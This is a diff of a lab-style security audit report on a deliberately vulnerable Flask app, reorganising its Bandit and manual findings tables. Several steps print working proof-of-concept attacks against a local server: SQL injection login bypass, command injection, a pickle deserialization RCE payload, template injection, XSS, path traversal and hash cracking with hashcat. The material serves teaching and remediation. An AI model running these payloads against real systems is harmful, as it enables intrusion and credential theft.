@@ -458,6 +458,8 @@ Bandit's 12 alerts collapse into 6 real vulnerabilities, because several alerts 
 
 Python + Flask was chosen because it is widely used for web backends. The same flaw classes exist in Java (Spring, Android) and JavaScript (Node/Express).
 
+---
+
 ### 🐾 Step 2: Prepare the environment
 
 ```bash
@@ -467,17 +469,88 @@ pip install flask bandit
 ```
 Put these files in the `audit` folder: `vulnerable_app.py`, `secure_app.py`, `exploit_tests.py`.
 
+---
+
 ### 🐾 Step 3: Run the static analyzer on the vulnerable app
 
 ```bash
 bandit -r vulnerable_app.py -f txt -o bandit_before.txt
 cat bandit_before.txt
 ```
-Read each alert: rule ID (e.g. B608), severity, confidence, CWE, line number. Result: 12 alerts → Part A below.
+Read each alert: rule ID (e.g. B608), severity, confidence, CWE, line number. The output file is available at **`/Task3/output_files/bandit_before.txt`**
 
 ---
 
 ![1_bandit_before.png](/Task3/screenshots/1_bandit_before.png)
+
+---
+
+#### Findings reported by Bandit (static analysis)
+
+Raw Bandit alerts (12).
+
+| # | Rule | Sev. / Conf. | CWE | Line | Alert |
+|---|---|---|---|---|---|
+| 1 | B403 | Low / High | 502 | 3 | `import pickle` flagged |
+| 2 | B404 | Low / High | 78 | 5 | `import subprocess` flagged |
+| 3 | B105 | Low / Medium | 259 | 10 | Hard-coded password string (`secret_key`) |
+| 4 | B324 | **High** / High | 327 | 24 | Weak MD5 hash (default admin password) |
+| 5 | B324 | **High** / High | 327 | 31 | Weak MD5 hash (registration) |
+| 6 | B608 | Medium / Medium | 89 | 33 | SQL built by string formatting (register) |
+| 7 | B324 | **High** / High | 327 | 41 | Weak MD5 hash (login) |
+| 8 | B608 | Medium / Medium | 89 | 43 | SQL built by f-string (login) |
+| 9 | B602 | **High** / High | 78 | 86 | `subprocess` with `shell=True` |
+| 10 | B301 | Medium / High | 502 | 92 | `pickle.loads` on untrusted data |
+| 11 | B201 | **High** / Medium | 94 | 108 | Flask `debug=True` |
+| 12 | B104 | Medium / Medium | 605 | 108 | Binding to `0.0.0.0` |
+
+The 6 vulnerabilities these alerts represent.
+
+| ID | Vulnerability | Bandit alerts | Severity (our rating) | Proof of concept (Step 5) |
+|---|---|---|---|---|
+| A1 | **SQL injection** (login bypass, data tampering) | 6, 8 | Critical | `curl -i -X POST $B/login --data-urlencode "username=admin' --" --data-urlencode "password=x"` → `302 FOUND` (logged in as admin without a password) |
+| A2 | **OS command injection** | 2, 9 | Critical | `curl -G $B/ping --data-urlencode "host=127.0.0.1;id"` → output contains `uid=1000(kali)…` |
+| A3 | **Insecure deserialization → remote code execution** | 1, 10 | Critical | POST a pickled object whose `__reduce__` returns `eval(...)` to `/restore` → server executes it (response `RCE-42`)* |
+| A4 | **Debug mode on + listening on all interfaces** (Werkzeug debugger gives code execution) | 11, 12 | Critical | Visible in startup log: `Debug mode: on`, `Running on all addresses (0.0.0.0)` |
+| A5 | **Weak password hashing** (unsalted MD5, crackable in seconds) | 4, 5, 7 | High | `admin` hash `0192023a7bbd73250516f069df18b500` equals `md5("admin123")` |
+| A6 | **Hard-coded secret key** (anyone with the source can forge session cookies) | 3 | High | `secret_key = "supersecret123"` at line 10 |
+
+* A3 command to use:
+
+````bash
+python - <<'EOF'
+import pickle, urllib.request
+
+class Evil:
+    def __reduce__(self):
+        return (eval, ("'RCE-' + str(40 + 2)",))
+
+req = urllib.request.Request("http://127.0.0.1:5000/restore", data=pickle.dumps(Evil()))
+print(urllib.request.urlopen(req).read())
+EOF
+````
+
+* A5 commands to use :
+
+````bash
+B=http://127.0.0.1:5000
+curl -s -b "is_admin=1" $B/admin/users
+````
+
+Compare the hash value obtained to the result of :
+
+````bash
+echo -n "admin123" | md5sum
+````
+
+OR guess by brute-force attack:
+
+````bash
+echo '0192023a7bbd73250516f069df18b500' > hash.txt
+hashcat -m 0 -a 0 hash.txt /usr/share/wordlists/rockyou.txt
+````
+
+**Reading the Bandit output:** alerts 1 and 2 are import-level warnings (Low); they point at risky modules, and the real danger is at the calls in alerts 9 and 10. Triage means grouping alerts like this, not counting them.
 
 ---
 
@@ -497,7 +570,82 @@ Static analysis has blind spots, so read the code route by route and ask these q
 
 6. **Output:** what does the response leak (hashes, user input, errors, headers)?
 
-Result: 11 additional issues → Part B below. Each was confirmed with a proof of concept (Step 5).
+#### Findings discovered manually (not reported by Bandit)
+
+Bandit could not see these vulnerabilities because they are logic, access-control or data-flow problems, not "dangerous function" patterns.
+
+| ID | Vulnerability | Line(s) | CWE / OWASP | Severity | How it was found | Proof of concept |
+|---|---|---|---|---|---|---|
+| B1 | **Server-side template injection** (user input concatenated into a Jinja template) | 53 | CWE-1336 · A03 | Critical | Sink review: `render_template_string("…" + q + "…")` | `curl -G $B/search --data-urlencode "q={{7*7}}"` → `Results for 49` (template code executed; escalates to RCE) |
+| B2 | **Broken access control: admin decided by a client-controlled cookie** | 99 | CWE-285/639 · A01 | Critical | Access-control review of `/admin/users` | `curl -b "is_admin=1" $B/admin/users` → user list returned with no login |
+| B3 | **Path traversal on download** | 80 | CWE-22 · A01 | High | Input→file-path sink review | `curl "$B/download?name=../secret.txt"` → contents of a file outside `uploads/` |
+| B4 | **Path traversal + unrestricted upload** (filename trusted, no type or size limit) | 74 | CWE-22/434 · A01/A04 | High | Input→file-path sink review | `curl -F "file=@x.txt;filename=../pwn.txt" $B/upload` → file written outside `uploads/` |
+| B5 | **Reflected XSS** | 53 | CWE-79 · A03 | High | Output review | `curl -G $B/search --data-urlencode "q=<script>alert(1)</script>"` → script returned unescaped in HTML |
+| B6 | **IDOR**: any caller can read any note by ID, no login, no owner check | 56–59 | CWE-639 · A01 | High | Object-level authorization review | `curl $B/note/1` → another user's note |
+| B7 | **Default admin credentials** (`admin` / `admin123`) created at startup | 24 | CWE-1392 · A07 | High | Reading initialization code | Log in with `admin` / `admin123` |
+| B8 | **Password hashes exposed** by the admin endpoint | 100 | CWE-200 · A02 | Medium | Output review | Response of B2 contains the hash column |
+| B9 | **No CSRF protection** on state-changing requests | 64–67 | CWE-352 · A01 | Medium | State-change review | `curl -X POST $B/note -d "body=hello"` accepted with no token |
+| B10 | **Open redirect** via `?next=` | 46 | CWE-601 · A01 | Medium | Redirect sink review | `curl -i -X POST "$B/login?next=https://evil.example" …` → `Location: https://evil.example` |
+| B11 | **Session and hardening gaps**: no `session.clear()` at login (fixation), cookies without `Secure`/`SameSite`, username echoed in the error message (line 47), no security headers | 45–47, config | CWE-384/1004/209 · A05/A07 | Medium | Session and response review | Inspect `Set-Cookie` and response headers; error text reflects the username |
+
+To prove B4 :
+
+````bash
+echo "x" > x.txt
+curl -F "file=@x.txt;filename=../pwn.txt" $B/upload
+````
+
+Then we check 
+
+````bash
+ls uploads/pwn.txt      # should return : "No such file or directory"
+ls pwn.txt               # should list pwn.txt
+````
+
+---
+
+For B6 :
+
+````bash
+B=http://127.0.0.1:5000
+
+# 1) Admin login (via SQLi bypass) and retaining the session cookie
+
+curl -s -c admin_cookies.txt -X POST $B/login \
+  --data-urlencode "username=admin' --" --data-urlencode "password=x" -o /dev/null
+
+# 2) The admin creates a "confidential" note
+
+curl -s -b admin_cookies.txt -X POST $B/note --data-urlencode "body=ADMIN-SECRET-NOTE"
+
+# 3) ANYONE—without cookies, without needing to log in—can read the note by its number
+
+curl -s $B/note/1
+````
+
+For B7 :
+
+````bash
+B=http://127.0.0.1:5000
+curl -i -X POST $B/login --data-urlencode "username=admin" --data-urlencode "password=admin123"
+````
+
+For B10 :
+
+````bash
+B=http://127.0.0.1:5000
+curl -i -X POST "$B/login?next=https://evil.example" \
+  --data-urlencode "username=admin" --data-urlencode "password=admin123"
+````
+
+For B11 :
+
+````bash
+B=http://127.0.0.1:5000
+curl -s -X POST $B/login --data-urlencode "username=bob" --data-urlencode "password=mauvais"
+````
+
+---
 
 ### 🐾 Step 5: Prove each finding by exploiting it (on your own machine only)
 
@@ -572,7 +720,9 @@ curl -s http://127.0.0.1:5000/search?q=test
 
 If cat server.log shows `Running on http://127.0.0.1:5000` with no error, and curl returns `<h1>Results for test</h1>`, the server is running well and you are good to go !
 
-Then run the commands listed with each finding in Part A and Part B. Stop the server afterwards (`pkill -f vulnerable_app.py`).
+Then run the commands listed with each finding (discovered by Bandit and discovered manually). 
+
+Stop the server afterwards (`pkill -f vulnerable_app.py`).
 
 ---
 
@@ -585,6 +735,10 @@ Then run the commands listed with each finding in Part A and Part B. Stop the se
 ---
 
 ![2_vulnerable_3.png](/Task3/screenshots/2_vulnerable_3.png)
+
+---
+
+### Proof of concept for Bandit findings
 
 ---
 
@@ -604,6 +758,14 @@ Then run the commands listed with each finding in Part A and Part B. Stop the se
 
 ---
 
+### Proof of concept for manual findings
+
+---
+
+![4_manual_1.png](/Task3/screenshots/4_manual_1.png)
+
+---
+
 ### 🐾 Step 6: Run the automated exploit comparison
 
 ```bash
@@ -617,9 +779,13 @@ Every run also writes a timestamped report pair to `./reports/` (change with `--
 
 Suggested workflow: the security team commits or attaches the report with the findings; developers fix, re-run, and attach the new report as proof; the file hashes show exactly which code version each report covers.
 
+---
+
 ### 🐾 Step 7: Fix the code
 
 Apply the remediations in section 5 (already implemented in `secure_app.py`).
+
+---
 
 ### 🐾 Step 8: Re-scan and re-test
 
@@ -635,137 +801,11 @@ export APP_HTTPS=0          # only for local HTTP testing; leave unset behind HT
 python secure_app.py
 ```
 
+---
+
 ### 🐾 Step 9: Document
 
-Record for each finding: description, location, CWE/OWASP category, severity, how it was found, proof of concept, fix, and verification result (this report).
-
----
-
-## 💡Findings
-
----
-
-### Findings reported by Bandit (static analysis)
-
-Raw Bandit alerts (12).
-
-| # | Rule | Sev. / Conf. | CWE | Line | Alert |
-|---|---|---|---|---|---|
-| 1 | B403 | Low / High | 502 | 3 | `import pickle` flagged |
-| 2 | B404 | Low / High | 78 | 5 | `import subprocess` flagged |
-| 3 | B105 | Low / Medium | 259 | 10 | Hard-coded password string (`secret_key`) |
-| 4 | B324 | **High** / High | 327 | 24 | Weak MD5 hash (default admin password) |
-| 5 | B324 | **High** / High | 327 | 31 | Weak MD5 hash (registration) |
-| 6 | B608 | Medium / Medium | 89 | 33 | SQL built by string formatting (register) |
-| 7 | B324 | **High** / High | 327 | 41 | Weak MD5 hash (login) |
-| 8 | B608 | Medium / Medium | 89 | 43 | SQL built by f-string (login) |
-| 9 | B602 | **High** / High | 78 | 86 | `subprocess` with `shell=True` |
-| 10 | B301 | Medium / High | 502 | 92 | `pickle.loads` on untrusted data |
-| 11 | B201 | **High** / Medium | 94 | 108 | Flask `debug=True` |
-| 12 | B104 | Medium / Medium | 605 | 108 | Binding to `0.0.0.0` |
-
-The 6 vulnerabilities these alerts represent.
-
-| ID | Vulnerability | Bandit alerts | Severity (our rating) | Proof of concept (Step 5) |
-|---|---|---|---|---|
-| A1 | **SQL injection** (login bypass, data tampering) | 6, 8 | Critical | `curl -i -X POST $B/login --data-urlencode "username=admin' --" --data-urlencode "password=x"` → `302 FOUND` (logged in as admin without a password) |
-| A2 | **OS command injection** | 2, 9 | Critical | `curl -G $B/ping --data-urlencode "host=127.0.0.1;id"` → output contains `uid=1000(kali)…` |
-| A3 | **Insecure deserialization → remote code execution** | 1, 10 | Critical | POST a pickled object whose `__reduce__` returns `eval(...)` to `/restore` → server executes it (response `RCE-42`)* |
-| A4 | **Debug mode on + listening on all interfaces** (Werkzeug debugger gives code execution) | 11, 12 | Critical | Visible in startup log: `Debug mode: on`, `Running on all addresses (0.0.0.0)` |
-| A5 | **Weak password hashing** (unsalted MD5, crackable in seconds) | 4, 5, 7 | High | `admin` hash `0192023a7bbd73250516f069df18b500` equals `md5("admin123")` |
-| A6 | **Hard-coded secret key** (anyone with the source can forge session cookies) | 3 | High | `secret_key = "supersecret123"` at line 10 |
-
-* A3 command to use:
-
-````bash
-python - <<'EOF'
-import pickle, urllib.request
-
-class Evil:
-    def __reduce__(self):
-        return (eval, ("'RCE-' + str(40 + 2)",))
-
-req = urllib.request.Request("http://127.0.0.1:5000/restore", data=pickle.dumps(Evil()))
-print(urllib.request.urlopen(req).read())
-EOF
-````
-
-* A5 commands to use :
-
-````bash
-B=http://127.0.0.1:5000
-curl -s -b "is_admin=1" $B/admin/users
-````
-
-Compare the hash value obtained to the result of :
-
-````bash
-echo -n "admin123" | md5sum
-````
-
-OR guess by brute-force attack:
-
-````bash
-echo '0192023a7bbd73250516f069df18b500' > hash.txt
-hashcat -m 0 -a 0 hash.txt /usr/share/wordlists/rockyou.txt
-````
-
-**Reading the Bandit output:** alerts 1 and 2 are import-level warnings (Low); they point at risky modules, and the real danger is at the calls in alerts 9 and 10. Triage means grouping alerts like this, not counting them.
-
----
-
-### Findings discovered manually (not reported by Bandit)
-
-Bandit could not see these vulnerabilities because they are logic, access-control or data-flow problems, not "dangerous function" patterns.
-
-| ID | Vulnerability | Line(s) | CWE / OWASP | Severity | How it was found | Proof of concept |
-|---|---|---|---|---|---|---|
-| B1 | **Server-side template injection** (user input concatenated into a Jinja template) | 53 | CWE-1336 · A03 | Critical | Sink review: `render_template_string("…" + q + "…")` | `curl -G $B/search --data-urlencode "q={{7*7}}"` → `Results for 49` (template code executed; escalates to RCE) |
-| B2 | **Broken access control: admin decided by a client-controlled cookie** | 99 | CWE-285/639 · A01 | Critical | Access-control review of `/admin/users` | `curl -b "is_admin=1" $B/admin/users` → user list returned with no login |
-| B3 | **Path traversal on download** | 80 | CWE-22 · A01 | High | Input→file-path sink review | `curl "$B/download?name=../secret.txt"` → contents of a file outside `uploads/` |
-| B4 | **Path traversal + unrestricted upload** (filename trusted, no type or size limit) | 74 | CWE-22/434 · A01/A04 | High | Input→file-path sink review | `curl -F "file=@x.txt;filename=../pwn.txt" $B/upload` → file written outside `uploads/` |
-| B5 | **Reflected XSS** | 53 | CWE-79 · A03 | High | Output review | `curl -G $B/search --data-urlencode "q=<script>alert(1)</script>"` → script returned unescaped in HTML |
-| B6 | **IDOR**: any caller can read any note by ID, no login, no owner check | 56–59 | CWE-639 · A01 | High | Object-level authorization review | `curl $B/note/1` → another user's note |
-| B7 | **Default admin credentials** (`admin` / `admin123`) created at startup | 24 | CWE-1392 · A07 | High | Reading initialization code | Log in with `admin` / `admin123` |
-| B8 | **Password hashes exposed** by the admin endpoint | 100 | CWE-200 · A02 | Medium | Output review | Response of B2 contains the hash column |
-| B9 | **No CSRF protection** on state-changing requests | 64–67 | CWE-352 · A01 | Medium | State-change review | `curl -X POST $B/note -d "body=hello"` accepted with no token |
-| B10 | **Open redirect** via `?next=` | 46 | CWE-601 · A01 | Medium | Redirect sink review | `curl -i -X POST "$B/login?next=https://evil.example" …` → `Location: https://evil.example` |
-| B11 | **Session and hardening gaps**: no `session.clear()` at login (fixation), cookies without `Secure`/`SameSite`, username echoed in the error message (line 47), no security headers | 45–47, config | CWE-384/1004/209 · A05/A07 | Medium | Session and response review | Inspect `Set-Cookie` and response headers; error text reflects the username |
-
-To prove B4 :
-
-````bash
-echo "x" > x.txt
-curl -F "file=@x.txt;filename=../pwn.txt" $B/upload
-````
-
-Then we check 
-
-````bash
-ls uploads/pwn.txt      # should return : "No such file or directory"
-ls pwn.txt               # should list pwn.txt
-````
-
----
-
-For B6 :
-
-````bash
-B=http://127.0.0.1:5000
-
-# 1) Admin login (via SQLi bypass) and retaining the session cookie
-
-curl -s -c admin_cookies.txt -X POST $B/login \
-  --data-urlencode "username=admin' --" --data-urlencode "password=x" -o /dev/null
-
-# 2) The admin creates a "confidential" note
-
-curl -s -b admin_cookies.txt -X POST $B/note --data-urlencode "body=ADMIN-SECRET-NOTE"
-
-# 3) ANYONE—without cookies, without needing to log in—can read the note by its number
-
-curl -s $B/note/1
-````
+Record for each finding: description, location, CWE/OWASP category, severity, how it was found, proof of concept, fix, and verification result (included in steps 3 and 4 of this report).
 
 ---
 
